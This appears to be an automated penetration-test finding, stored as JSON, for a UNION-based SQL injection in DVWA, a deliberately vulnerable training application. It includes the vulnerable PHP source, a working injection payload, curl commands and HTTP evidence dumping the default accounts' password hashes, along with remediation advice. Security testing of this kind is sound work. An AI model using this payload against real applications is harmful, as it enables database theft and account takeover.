@@ -1,0 +1,43 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page `id` parameter",
+    "severity": "medium",
+    "timestamp": "2026-12-11 04:18:40 UTC",
+    "description": "The `id` parameter of the SQL Injection module is concatenated directly into the SQL query without binding or escaping at DVWA security level Low. A UNION-based payload returns every row of the `users` table, disclosing all usernames, password hashes, and real names.",
+    "impact": "The proof of concept returns every row of the `users` table: usernames, MD5 password hashes, and first/last names for all five accounts. The disclosed hashes are unsalted MD5 and crack offline in seconds, enabling full account takeover of every application account, including the administrative one. The same injection permits reading any other table in the database.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low the module builds the query by string concatenation, with no prepared statement and no escaping:\n\n```php title=low.php startLineNumber=8 endLineNumber=14\n$id = $_GET[ 'id' ];\n$query  = \"SELECT first_name, last_name FROM users WHERE user_id = '$id';\";\n$result = mysqli_query($GLOBALS[\"___mysqli_ston\"], $query) or die( '<pre>' . ((is_object($GLOBALS[\"___mysqli_ston\"])) ? mysqli_error($GLOBALS[\"___mysqli_ston\"]) : (($___mysqli_res = mysqli_connect_error()) ? $___mysqli_res : false)) . '</pre>' );\n```\n\nThe user-supplied value is interpolated inside single quotes, so a quote character in the request terminates the literal and lets SQL syntax follow. The module also renders the result of every returned row into the output table and echoes the raw MySQL error on failure, giving both a verbose error channel and a clean in-band extraction channel.\n\nThe payload `1' UNION SELECT user, password FROM users-- -` closes the string literal, unions a second result set of matching shape (two columns, both text) onto the original `SELECT first_name, last_name`, and comments out the trailing quote and semicolon. Because the first branch matches `user_id = 1` and the UNION branch selects from `users` without a predicate, all rows are returned and each is rendered with the username in the First name field and the hash in the Surname field.\n\nFor contrast, the Impossible level uses a bound parameter (`$stmt->bind_param( 'i', $id )`) and therefore does not permit the same injection, confirming the flaw is the missing parameterization at Low.",
+    "poc_description": "1. Authenticate to the application at `/login.php` with a valid account and keep the session cookie.\n2. Ensure the application security level is Low so the unparameterized query is in effect.\n3. Send a baseline request to `/vulnerabilities/sqli/?id=1&Submit=Submit` and confirm the page returns the First name / Surname row for user 1.\n4. Send the error probe `id=1'` and observe the raw SQL syntax error disclosing the server version and the source file, confirming the input reaches the query.\n5. Send the UNION payload `id=1' UNION SELECT user, password FROM users-- -` (URL-encoded as `id=1%27+UNION+SELECT+user%2Cpassword+FROM+users--+-&Submit=Submit`).\n6. Observe all five rows of the `users` table rendered in the output: admin, gordonb, 1337, pablo, smithy, each paired with its password hash.",
+    "poc_script_code": "```bash\n# Baseline request\ncurl -s -b cookies.txt \"http://host.docker.internal:4280/vulnerabilities/sqli/?id=1&Submit=Submit\"\n\n# Error probe\ncurl -s -b cookies.txt \"http://host.docker.internal:4280/vulnerabilities/sqli/?id=1%27&Submit=Submit\"\n\n# UNION payload that dumps the users table\ncurl -s -b cookies.txt \"http://host.docker.internal:4280/vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2Cpassword+FROM+users--+-&Submit=Submit\"\n```\n\nExact URL-encoded payload string for the `id` parameter:\n\n```\n1%27+UNION+SELECT+user%2Cpassword+FROM+users--+-\n```\n\nDecoded payload:\n\n```\n1' UNION SELECT user,password FROM users-- -\n```",
+    "remediation_steps": "Replace the string-concatenated query with a parameterized prepared statement that binds the identifier as an integer, as the Impossible security level already does. Reject non-numeric input before it reaches the query. Suppress raw database error output in responses and log it server-side instead. Apply least privilege to the database account used by the application so that it cannot read tables it does not need.",
+    "evidence": "Baseline request (`id=1`), returns only the single legitimate row:\n\n```http\nGET /vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\n```\n\n```html\nID: 1First name: adminSurname: admin\n```\n\nError probe (`id=1'`), confirming the input reaches the query unescaped:\n\n```html\nYou have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near ''1''' at line 1 in /var/www/html/vulnerabilities/sqli/source/low.php:11\n```\n\nUNION payload (`id=1' UNION SELECT user,password FROM users-- -`), returning every row of the `users` table:\n\n```http\nGET /vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2Cpassword+FROM+users--+-&Submit=Submit HTTP/1.1\nHost: host.docker.internal:4280\n```\n\n```html\nID: 1' UNION SELECT user,password FROM users-- -First name: adminSurname: admin\nID: 1' UNION SELECT user,password FROM users-- -First name: adminSurname: 5f4dcc3b5aa765d61d8327deb882cf99\nID: 1' UNION SELECT user,password FROM users-- -First name: gordonbSurname: e99a18c428cb38d5f260853678922e03\nID: 1' UNION SELECT user,password FROM users-- -First name: 1337Surname: 8d3533d75ae2c3966d7e0d4fcc69216b\nID: 1' UNION SELECT user,password FROM users-- -First name: pabloSurname: 0d107d09f5bbe40cade3de5c71e9e9b7\nID: 1' UNION SELECT user,password FROM users-- -First name: smithySurname: 5f4dcc3b5aa765d61d8327deb882cf99\n```",
+    "assumptions": "Requires an authenticated session (the module redirects unauthenticated users to the login page) and the application security level set to Low, which is the state under test. The database is expected to hold a `users` table with `user` and `password` columns, as shipped.",
+    "counterevidence": "The target is intentionally vulnerable training software, so the presence of an injection is by design and not a regression in a production product; the finding is nevertheless demonstrated databank disclosure and the technique generalizes to real applications. The module also requires a valid session, which lowers the required attacker position from unauthenticated to authenticated low privilege, and this is reflected in the CVSS privileges metric rather than being ignored. Checked for and found absent: no input validation, no escaping, no WAF or rate limiting on the parameter, and no output encoding that would suppress the returned rows; the baseline and payload requests differ only in the `id` value and the response differs only in the number of rows returned, which rules out a static or cached response as the cause of the disclosure.",
+    "confidence": "high",
+    "severity_change_conditions": "If the module were reachable without authentication, or if the database account held file or command privileges permitting OS-level interaction, this would rise to critical; if the application used prepared statements at the deployed security level, the finding would drop to informational.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "451",
+      "449",
+      "450"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "1f55d2ca",
+    "agent_name": "SQLi Validation & Reporting"
+  }
+]
